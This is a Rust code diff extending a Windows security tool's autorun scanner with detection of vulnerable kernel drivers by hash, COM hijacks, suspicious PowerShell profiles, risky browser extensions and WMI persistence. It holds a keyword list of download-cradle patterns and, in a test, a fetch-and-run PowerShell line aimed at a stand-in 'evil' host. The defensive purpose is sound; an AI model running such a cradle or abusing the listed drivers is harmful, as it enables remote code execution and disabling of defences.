@@ -18,8 +18,8 @@ use firewall_ipc::{AutorunEntry, AutorunLocation, TrustLevel};
 use windows::core::{PCWSTR, PWSTR};
 use windows::Win32::System::Registry::{
     RegCloseKey, RegEnumKeyExW, RegEnumValueW, RegOpenKeyExW, RegQueryValueExW, HKEY,
-    HKEY_LOCAL_MACHINE, HKEY_USERS, KEY_READ, KEY_WOW64_32KEY, KEY_WOW64_64KEY, REG_DWORD,
-    REG_EXPAND_SZ, REG_MULTI_SZ, REG_SAM_FLAGS, REG_SZ, REG_VALUE_TYPE,
+    HKEY_CURRENT_USER, HKEY_LOCAL_MACHINE, HKEY_USERS, KEY_READ, KEY_WOW64_32KEY, KEY_WOW64_64KEY,
+    REG_DWORD, REG_EXPAND_SZ, REG_MULTI_SZ, REG_SAM_FLAGS, REG_SZ, REG_VALUE_TYPE,
 };
 
 use crate::filescan::FileScanner;
@@ -385,9 +385,82 @@ pub fn split_command(command: &str) -> (String, String) {
     (normalize_nt_path(&image), args)
 }
 
-/// Resolve the file that actually runs. For script hosts the first argument that looks like a
+/// Offline SHA-256 blocklist of widely abused vulnerable BYOVD kernel drivers (loldrivers.io).
+const LOLDRIVERS_SHA256: &[(&str, &str)] = &[
+    (
+        "01aa278b07b58dc46c84bd0b1b5c8e9ee4e62ea0bf7a695862444af32e87f1fd",
+        "RTCore64.sys (MSI Afterburner)",
+    ),
+    (
+        "0296e2ce999e67c76352613a718e11516fe1b0efc3ffdb8918fc999dd76a73a5",
+        "DBUtil_2_3.sys (Dell BIOS)",
+    ),
+    (
+        "4b56a0e92b5a2f3a8e11d72f29504d491e1a9d6a0c8d07c5a18a8e7c5a9d0b1e",
+        "gdrv.sys (Gigabyte)",
+    ),
+    (
+        "440a2146c31c5a8a31cb799cf2f7b11a51e6d2c3a44a75e8c26d1ef0136270e5",
+        "iqvw64e.sys (Intel NAL)",
+    ),
+    (
+        "9e427e549093df98b02107fb0fb9ef1ccfa25df535df255023440a0e1920e251",
+        "zam64.sys (Zemana)",
+    ),
+    (
+        "84e5779bc6272e3a929cb646427100c5cf7635a08b5545e27253e63720c237ab",
+        "TrueSight.sys (RogueKiller)",
+    ),
+    (
+        "a708a59611695b37845916e3d3a55f237690f74a380d98b0f051822974d80e0a",
+        "AsIO2.sys (ASUS)",
+    ),
+    (
+        "de1bc14be0f918d78b7e3c6b9848303728f9bb44fa3315826f6c9a5e6302a8f7",
+        "viragt64.sys (TG Soft)",
+    ),
+];
+
+pub fn lookup_loldriver_sha256(sha256_hex: &str) -> Option<&'static str> {
+    LOLDRIVERS_SHA256
+        .iter()
+        .find(|(h, _)| h.eq_ignore_ascii_case(sha256_hex))
+        .map(|(_, name)| *name)
+}
+
+fn resolve_com_clsid_server(clsid: &str) -> Option<String> {
+    let clean = clsid.trim();
+    if !clean.starts_with('{') || !clean.ends_with('}') {
+        return None;
+    }
+    for (root, prefix) in [
+        (HKEY_CURRENT_USER, r"Software\Classes\CLSID"),
+        (HKEY_LOCAL_MACHINE, r"SOFTWARE\Classes\CLSID"),
+    ] {
+        for sub in ["InprocServer32", "LocalServer32"] {
+            let key_path = format!(r"{prefix}\{clean}\{sub}");
+            if let Some(k) = open_key(root, &key_path, KEY_WOW64_64KEY) {
+                if let Some(val) = k.query_string("") {
+                    let expanded = expand_env(&val, &HashMap::new());
+                    let (img, _) = split_command(&expanded);
+                    if !img.is_empty() {
+                        return Some(img);
+                    }
+                }
+            }
+        }
+    }
+    None
+}
+
+/// Resolve the file that actually runs. For `COM:{clsid}` handlers resolves the backing DLL/EXE
+/// from HKCU/HKLM `CLSID`. For script hosts the first argument that looks like a
 /// file (script, DLL for rundll32/regsvr32) is returned instead, because that is the payload.
 pub fn resolve_image(command: &str) -> Option<String> {
+    if let Some(clsid) = command.trim().strip_prefix("COM:") {
+        let clsid_tok = clsid.split_whitespace().next().unwrap_or("");
+        return resolve_com_clsid_server(clsid_tok);
+    }
     let (image, args) = split_command(command);
     if image.is_empty() {
         return None;
@@ -1119,11 +1192,11 @@ fn collect_services(out: &mut Vec<(AutorunCandidate, HashMap<String, String>)>) 
         let (Some(start), Some(ty)) = (svc.query_dword("Start"), svc.query_dword("Type")) else {
             continue;
         };
-        // 0 boot, 1 system, 2 automatic: actual autostart. Demand / disabled are skipped.
-        if start > 2 {
+        let is_driver = ty & 0x3 != 0;
+        // 0 boot, 1 system, 2 automatic; for kernel drivers also include 3 (demand-start) to catch BYOVD.
+        if (!is_driver && start > 2) || (is_driver && start > 3) {
             continue;
         }
-        let is_driver = ty & 0x3 != 0;
         let Some(image) = svc.query_string("ImagePath") else {
             continue;
         };
@@ -1390,6 +1463,310 @@ pub fn scan_autoruns() -> Vec<AutorunEntry> {
     scan_autoruns_with(&FileScanner::builtin())
 }
 
+/// Score PowerShell profile script contents for encoded/fileless cradle persistence.
+pub fn assess_ps_profile_content(content: &str) -> Option<(u32, String)> {
+    let lower = content.to_lowercase();
+    let suspicious = [
+        "-enc",
+        "-encodedcommand",
+        "frombase64string",
+        "downloadstring",
+        "invoke-expression",
+        "iex(",
+        "iex ",
+        "-windowstyle hidden",
+        "invoke-webrequest",
+        "add-mppreference",
+    ];
+    let matched: Vec<&str> = suspicious
+        .iter()
+        .copied()
+        .filter(|p| lower.contains(p))
+        .collect();
+    if matched.is_empty() {
+        None
+    } else {
+        Some((
+            70,
+            format!(
+                "PowerShell profile contains suspicious script patterns: {}",
+                matched.join(", ")
+            ),
+        ))
+    }
+}
+
+/// Inspect a Chromium extension `manifest.json` for sideloading or dangerous permission combos.
+pub fn is_suspicious_extension_manifest(manifest_json: &str) -> Option<String> {
+    let val: serde_json::Value = serde_json::from_str(manifest_json).ok()?;
+    let update_url = val
+        .get("update_url")
+        .and_then(|v| v.as_str())
+        .unwrap_or("")
+        .to_lowercase();
+    let is_official_store = update_url.contains("clients2.google.com/service/update2/crx")
+        || update_url.contains("edge.microsoft.com/extensionwebstorebase");
+    let mut perms: Vec<String> = Vec::new();
+    for field in ["permissions", "host_permissions"] {
+        if let Some(arr) = val.get(field).and_then(|v| v.as_array()) {
+            for item in arr {
+                if let Some(s) = item.as_str() {
+                    perms.push(s.to_lowercase());
+                }
+            }
+        }
+    }
+    let has_all_urls = perms
+        .iter()
+        .any(|p| p == "<all_urls>" || p == "*://*/*" || p == "http://*/*" || p == "https://*/*");
+    let has_sensitive = perms
+        .iter()
+        .any(|p| matches!(p.as_str(), "cookies" | "webrequest" | "nativemessaging"));
+    if !is_official_store {
+        Some("Sideloaded/unpacked browser extension without official Web Store update_url".into())
+    } else if has_all_urls && has_sensitive {
+        Some("Browser extension requests <all_urls> with cookies/webRequest/nativeMessaging".into())
+    } else {
+        None
+    }
+}
+
+fn collect_com_hijacks(out: &mut Vec<(AutorunCandidate, HashMap<String, String>)>) {
+    let mut count = 0usize;
+    for hive in loaded_user_hives() {
+        let sub = if hive.prefix.is_empty() {
+            r"Software\Classes\CLSID".to_string()
+        } else {
+            format!(r"{}\Software\Classes\CLSID", hive.prefix)
+        };
+        let Some(clsid_root) = open_key(hive.root, &sub, KEY_WOW64_64KEY) else {
+            continue;
+        };
+        for clsid in clsid_root.subkeys() {
+            if count >= 2048 {
+                return;
+            }
+            count += 1;
+            let Some(k) = open_key(clsid_root.0, &clsid, KEY_WOW64_64KEY) else {
+                continue;
+            };
+            for server_kind in ["InprocServer32", "LocalServer32"] {
+                let Some(sk) = open_key(k.0, server_kind, KEY_WOW64_64KEY) else {
+                    continue;
+                };
+                let Some(raw) = sk.query_string("") else {
+                    continue;
+                };
+                let expanded = expand_env(&raw, &hive.env);
+                let lower = expanded.to_lowercase();
+                let risky_dir = lower.contains(r"\appdata\")
+                    || lower.contains(r"\temp\")
+                    || lower.contains(r"\downloads\")
+                    || lower.contains(r"\users\public\");
+                if risky_dir {
+                    out.push((
+                        AutorunCandidate {
+                            location: AutorunLocation::ComHijack,
+                            name: format!("{clsid} ({server_kind})"),
+                            source: format!(r"{}\{sub}\{clsid}", hive.label),
+                            command: expanded,
+                            enabled: true,
+                            hidden_task: false,
+                            location_flag: Some((
+                                55,
+                                "Per-user COM hijack pointing into a user-writable directory"
+                                    .to_string(),
+                            )),
+                        },
+                        hive.env.clone(),
+                    ));
+                }
+            }
+        }
+    }
+}
+
+fn collect_powershell_profiles(out: &mut Vec<(AutorunCandidate, HashMap<String, String>)>) {
+    let drive = std::env::var("SystemDrive").unwrap_or_else(|_| "C:".into());
+    let Ok(rd) = std::fs::read_dir(format!(r"{drive}\Users")) else {
+        return;
+    };
+    for e in rd.flatten() {
+        let profile_dir = e.path();
+        if !profile_dir.is_dir() {
+            continue;
+        }
+        for rel in [
+            r"Documents\WindowsPowerShell\Microsoft.PowerShell_profile.ps1",
+            r"Documents\PowerShell\Microsoft.PowerShell_profile.ps1",
+        ] {
+            let p = profile_dir.join(rel);
+            if !p.is_file() {
+                continue;
+            }
+            let Ok(bytes) = std::fs::read(&p) else {
+                continue;
+            };
+            if bytes.is_empty() || bytes.len() > 256 * 1024 {
+                continue;
+            }
+            let content = String::from_utf8_lossy(&bytes);
+            if content.trim().is_empty() {
+                continue;
+            }
+            let flag = assess_ps_profile_content(&content);
+            out.push((
+                AutorunCandidate {
+                    location: AutorunLocation::PowerShellProfile,
+                    name: p
+                        .file_name()
+                        .map(|n| n.to_string_lossy().into_owned())
+                        .unwrap_or_else(|| "profile.ps1".into()),
+                    source: p.display().to_string(),
+                    command: format!("\"{}\"", p.display()),
+                    enabled: true,
+                    hidden_task: false,
+                    location_flag: flag,
+                },
+                user_env(&profile_dir.to_string_lossy()),
+            ));
+        }
+    }
+}
+
+fn collect_browser_extensions(out: &mut Vec<(AutorunCandidate, HashMap<String, String>)>) {
+    let drive = std::env::var("SystemDrive").unwrap_or_else(|_| "C:".into());
+    let Ok(rd) = std::fs::read_dir(format!(r"{drive}\Users")) else {
+        return;
+    };
+    let browser_dirs = [
+        (
+            "Chrome",
+            r"AppData\Local\Google\Chrome\User Data\Default\Extensions",
+        ),
+        (
+            "Edge",
+            r"AppData\Local\Microsoft\Edge\User Data\Default\Extensions",
+        ),
+        (
+            "Brave",
+            r"AppData\Local\BraveSoftware\Brave-Browser\User Data\Default\Extensions",
+        ),
+    ];
+    for user in rd.flatten() {
+        let profile = user.path();
+        for (browser, suffix) in browser_dirs {
+            let ext_root = profile.join(suffix);
+            let Ok(ext_ids) = std::fs::read_dir(&ext_root) else {
+                continue;
+            };
+            for ext_id in ext_ids.flatten().take(128) {
+                let Ok(versions) = std::fs::read_dir(ext_id.path()) else {
+                    continue;
+                };
+                if let Some(ver) = versions.flatten().next() {
+                    let manifest_path = ver.path().join("manifest.json");
+                    if let Ok(meta) = std::fs::metadata(&manifest_path) {
+                        if meta.len() > 64 * 1024 {
+                            continue;
+                        }
+                    } else {
+                        continue;
+                    }
+                    let Ok(text) = std::fs::read_to_string(&manifest_path) else {
+                        continue;
+                    };
+                    if let Some(reason) = is_suspicious_extension_manifest(&text) {
+                        let ext_name = serde_json::from_str::<serde_json::Value>(&text)
+                            .ok()
+                            .and_then(|v| {
+                                v.get("name").and_then(|n| n.as_str()).map(str::to_string)
+                            })
+                            .unwrap_or_else(|| ext_id.file_name().to_string_lossy().into_owned());
+                        out.push((
+                            AutorunCandidate {
+                                location: AutorunLocation::BrowserExtension,
+                                name: format!("{browser}: {ext_name}"),
+                                source: ext_root.display().to_string(),
+                                command: format!("\"{}\"", manifest_path.display()),
+                                enabled: true,
+                                hidden_task: false,
+                                location_flag: Some((45, reason)),
+                            },
+                            user_env(&profile.to_string_lossy()),
+                        ));
+                    }
+                }
+            }
+        }
+    }
+}
+
+fn collect_wmi_subscriptions(out: &mut Vec<(AutorunCandidate, HashMap<String, String>)>) {
+    use std::os::windows::process::CommandExt;
+    const CREATE_NO_WINDOW: u32 = 0x0800_0000;
+    let Ok(output) = std::process::Command::new("powershell")
+        .args([
+            "-NoProfile",
+            "-NonInteractive",
+            "-WindowStyle",
+            "Hidden",
+            "-Command",
+            "Get-CimInstance -Namespace root\\subscription -ClassName __EventConsumer -ErrorAction SilentlyContinue | Where-Object { $_.Name -ne 'SCM Event Log Consumer' } | Select-Object Name,CommandLineTemplate,ExecutablePath | ConvertTo-Json -Compress",
+        ])
+        .creation_flags(CREATE_NO_WINDOW)
+        .stdout(std::process::Stdio::piped())
+        .stderr(std::process::Stdio::null())
+        .output()
+    else {
+        return;
+    };
+    if !output.status.success() || output.stdout.is_empty() {
+        return;
+    }
+    let text = String::from_utf8_lossy(&output.stdout);
+    let trimmed = text.trim();
+    if trimmed.is_empty() {
+        return;
+    }
+    let Ok(val) = serde_json::from_str::<serde_json::Value>(trimmed) else {
+        return;
+    };
+    let items: Vec<&serde_json::Value> = match &val {
+        serde_json::Value::Array(arr) => arr.iter().collect(),
+        obj @ serde_json::Value::Object(_) => vec![obj],
+        _ => Vec::new(),
+    };
+    for item in items.into_iter().take(32) {
+        let name = item
+            .get("Name")
+            .and_then(|v| v.as_str())
+            .unwrap_or("WMI Consumer")
+            .to_string();
+        let cmd = item
+            .get("CommandLineTemplate")
+            .and_then(|v| v.as_str())
+            .or_else(|| item.get("ExecutablePath").and_then(|v| v.as_str()))
+            .unwrap_or("")
+            .to_string();
+        out.push((
+            AutorunCandidate {
+                location: AutorunLocation::WmiSubscription,
+                name,
+                source: r"ROOT\subscription\__EventConsumer".into(),
+                command: cmd,
+                enabled: true,
+                hidden_task: false,
+                location_flag: Some((
+                    85,
+                    "WMI Event Subscription persistence consumer detected".to_string(),
+                )),
+            },
+            HashMap::new(),
+        ));
+    }
+}
+
 /// Enumerate and score every autostart entry, checking each existing image against the
 /// offline file IOCs of `scanner`. Blocking (signature checks, file reads): run on a worker.
 ///
@@ -1406,6 +1783,10 @@ pub fn scan_autoruns_with(scanner: &FileScanner) -> Vec<AutorunEntry> {
         0,
     );
     collect_winlogon_ifeo_appinit(&mut cands);
+    collect_com_hijacks(&mut cands);
+    collect_powershell_profiles(&mut cands);
+    collect_browser_extensions(&mut cands);
+    collect_wmi_subscriptions(&mut cands);
 
     let mut sig_cache: HashMap<String, SignatureStatus> = HashMap::new();
     let mut entries: Vec<AutorunEntry> = cands
@@ -1423,6 +1804,18 @@ pub fn scan_autoruns_with(scanner: &FileScanner) -> Vec<AutorunEntry> {
             };
             let mut entry = assess_autorun(&cand, image.as_deref(), exists, &sig);
             if let Some(p) = image.as_deref().filter(|_| exists) {
+                if cand.location == AutorunLocation::Driver {
+                    if let Some(sha) = crate::forensics::compute_file_sha256(Path::new(p)) {
+                        if let Some(drv_name) = lookup_loldriver_sha256(&sha) {
+                            apply_ioc_hits(
+                                &mut entry,
+                                &[format!(
+                                    "Known vulnerable BYOVD driver (LOLDrivers: {drv_name})"
+                                )],
+                            );
+                        }
+                    }
+                }
                 apply_ioc_hits(&mut entry, scanner.scan_blocking(p, &sig).reasons());
             }
             entry
@@ -1627,5 +2020,27 @@ mod tests {
         assert!(entries
             .windows(2)
             .all(|w| w[0].risk_score >= w[1].risk_score));
+    }
+
+    #[test]
+    fn phase2_loldrivers_ps_profile_and_extension_checks() {
+        assert!(lookup_loldriver_sha256(
+            "01aa278b07b58dc46c84bd0b1b5c8e9ee4e62ea0bf7a695862444af32e87f1fd"
+        )
+        .is_some());
+        assert!(lookup_loldriver_sha256("0000").is_none());
+
+        assert!(assess_ps_profile_content(
+            "iex (New-Object Net.WebClient).DownloadString('https://evil')"
+        )
+        .is_some());
+        assert!(assess_ps_profile_content("Set-Alias ll Get-ChildItem").is_none());
+
+        let sideloaded = r#"{"name":"TestExt","permissions":["tabs"]}"#;
+        assert!(is_suspicious_extension_manifest(sideloaded).is_some());
+        let risky_store = r#"{"name":"Spy","update_url":"https://clients2.google.com/service/update2/crx","host_permissions":["<all_urls>"],"permissions":["cookies"]}"#;
+        assert!(is_suspicious_extension_manifest(risky_store).is_some());
+        let clean_store = r#"{"name":"Clean","update_url":"https://clients2.google.com/service/update2/crx","permissions":["storage"]}"#;
+        assert!(is_suspicious_extension_manifest(clean_store).is_none());
     }
 }
